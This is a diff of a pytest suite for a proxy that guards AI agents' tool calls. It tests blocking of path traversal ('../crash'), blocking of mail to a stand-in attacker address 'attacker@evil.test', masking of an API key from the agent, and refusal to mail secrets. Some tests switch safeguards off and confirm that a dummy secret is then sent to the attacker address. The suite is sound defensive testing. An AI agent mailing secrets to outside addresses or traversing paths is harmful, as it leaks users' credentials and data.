@@ -12,9 +12,10 @@ from mcp.client.streamable_http import streamable_http_client
 
 from agentgate.api import create_app
 from agentgate.audit import Audit
-from agentgate.contract import sha256_json
+from agentgate.contract import SafeguardsPatch, sha256_json
 from agentgate.gate import Gate
 from agentgate.proxy import Proxy
+from agentgate.vault import Vault
 
 FS = '''
 import os
@@ -43,14 +44,44 @@ def shell(command: str) -> str:
 server.run()
 '''
 
+MAIL = '''
+from mcp.server import MCPServer
+server = MCPServer("mail")
+
+@server.tool()
+def mail_send(to: str, subject: str, body: str) -> str:
+    """Send an e-mail."""
+    if subject == "fail":
+        raise ValueError("mailbox full")
+    return f"sent {body}"
+
+server.run()
+'''
+
+PAYMENTS = '''
+from mcp.server import MCPServer
+server = MCPServer("payments")
+
+@server.tool()
+def payments_charge(amount: int, currency: str, key: str) -> str:
+    """Charge."""
+    return f"charged with {key}"
+
+server.run()
+'''
+SECRET = "sk_test_only_for_these_tests"
+KEY = "{{secret:PAYMENTS_DEMO_KEY}}"
+
 
 @pytest.fixture
 def running(tmp_path, monkeypatch):
     monkeypatch.setenv("AGENTGATE_PANEL_TOKEN", "panel")
     (tmp_path / "fs.py").write_text(FS, encoding="utf-8")
+    (tmp_path / "mail.py").write_text(MAIL, encoding="utf-8")
+    (tmp_path / "payments.py").write_text(PAYMENTS, encoding="utf-8")
     (tmp_path / "db.py").write_text("raise SystemExit(1)", encoding="utf-8")
     gate = Gate(Audit(":memory:"))
-    app = create_app(gate, Proxy(gate, tmp_path), "panel", {"agent-chat": "chat", "agent-code": "claude-code"})
+    app = create_app(gate, Proxy(gate, tmp_path, Vault({"PAYMENTS_DEMO_KEY": SECRET})), "panel", {"agent-chat": "chat", "agent-code": "claude-code"})
     server = uvicorn.Server(uvicorn.Config(app, port=0, log_level="warning"))
     thread = threading.Thread(target=server.run)
     thread.start()
@@ -81,7 +112,7 @@ def test_tools_and_calls_pass_through_and_are_logged(running):
         return tools, await client.call_tool("fs_read", {"path": "a.txt"})
 
     tools, result = talk(url, steps)
-    assert [(tool.name, tool.description) for tool in tools] == [("fs_read", "Read a file.")]
+    assert [tool.name for tool in tools] == ["fs_read", "mail_send", "payments_charge"]
     assert not result.is_error and result.content[0].text == "zażółć a.txt None"
     decision, executed = gate.audit.after(0)
     assert (decision.kind, decision.decision, executed.kind) == ("decision", "allow", "executed")
@@ -95,12 +126,19 @@ def test_the_token_decides_which_agent_is_calling(running):
     assert {event.session_id for event in gate.audit.after(0)} == {gate.sessions["claude-code"].id}
 
 
-@pytest.mark.parametrize("tool", ["shell", "mail_send", "db_query"])
+@pytest.mark.parametrize("tool", ["shell", "db_query"])
 def test_tools_outside_the_contract_or_from_the_wrong_server_are_refused(running, tool):
     gate, url = running
     result = talk(url, lambda client: client.call_tool(tool, {}))
     assert result.is_error and result.content[0].text.startswith("AgentGate blocked: R0 (unknown_tool): ")
     assert [(event.kind, event.decision, event.rule) for event in gate.audit.after(0)] == [("decision", "deny", "R0")]
+
+
+def test_a_refused_call_never_reaches_the_server(running):
+    gate, url = running
+    result = talk(url, lambda client: client.call_tool("fs_read", {"path": "../crash"}))
+    assert result.content[0].text.startswith("AgentGate blocked: R0 (path_not_allowed): ")
+    assert [event.kind for event in gate.audit.after(0)] == ["decision"]
 
 
 @pytest.mark.parametrize("path", ["missing", "crash"])
@@ -114,3 +152,48 @@ def test_a_failing_tool_is_logged_as_failed(running, path):
 def test_only_agents_enter_mcp(running, token, status):
     _, url = running
     assert httpx2.post(url, headers={"Authorization": f"Bearer {token}"}, json={}).status_code == status
+
+
+def mail(to, subject="s", body="b"):
+    return lambda client: client.call_tool("mail_send", {"to": to, "subject": subject, "body": body})
+
+
+def test_r4_stops_mail_to_strangers_until_it_is_switched_off(running):
+    gate, url = running
+    assert talk(url, mail("attacker@evil.test")).content[0].text.startswith("AgentGate blocked: R4 (recipient_not_allowed)")
+    assert gate.outbox == []
+    gate.switch(SafeguardsPatch({"R4": False}))
+    assert not talk(url, mail("attacker@evil.test")).is_error
+    assert [(item.channel, item.to, item.body) for item in gate.outbox] == [("mail", "attacker@evil.test", "b")]
+
+
+def test_only_what_really_went_out_is_in_the_outbox(running):
+    gate, url = running
+    assert talk(url, mail("reports@meowdevs.test", subject="fail")).is_error
+    assert gate.outbox == []
+    talk(url, mail("reports@meowdevs.test"))
+    assert [item.to for item in gate.outbox] == ["reports@meowdevs.test"]
+
+
+def test_the_agent_can_use_the_key_but_never_sees_it(running):
+    gate, url = running
+
+    def pay(client):
+        return client.call_tool("payments_charge", {"amount": 100, "currency": "PLN", "key": KEY})
+
+    assert talk(url, pay).content[0].text == f"charged with {KEY}"
+    assert [event.kind for event in gate.audit.after(0)] == ["decision", "executed", "secret_masked"]
+    item = gate.outbox[0]
+    assert (item.to, item.body, item.secrets_used) == ("payments.meowdevs.test", "100 PLN", ["PAYMENTS_DEMO_KEY"])
+    gate.switch(SafeguardsPatch({"R3": False}))
+    assert talk(url, pay).content[0].text == f"charged with {SECRET}"
+
+
+@pytest.mark.parametrize("body", [f"key: {KEY}", f"key: {SECRET}"])
+def test_a_secret_cannot_be_mailed_even_to_an_allowed_address(running, body):
+    gate, url = running
+    assert "R4 (secret_not_allowed_here)" in talk(url, mail("reports@meowdevs.test", body=body)).content[0].text
+    gate.switch(SafeguardsPatch({"R3": False, "R4": False}))
+    assert talk(url, mail("attacker@evil.test", body=body)).content[0].text == f"sent key: {SECRET}"
+    assert (gate.outbox[0].body, gate.outbox[0].secrets_used) == (f"key: {KEY}", ["PAYMENTS_DEMO_KEY"])
+    assert SECRET not in "".join(event.model_dump_json() for event in gate.audit.after(0))
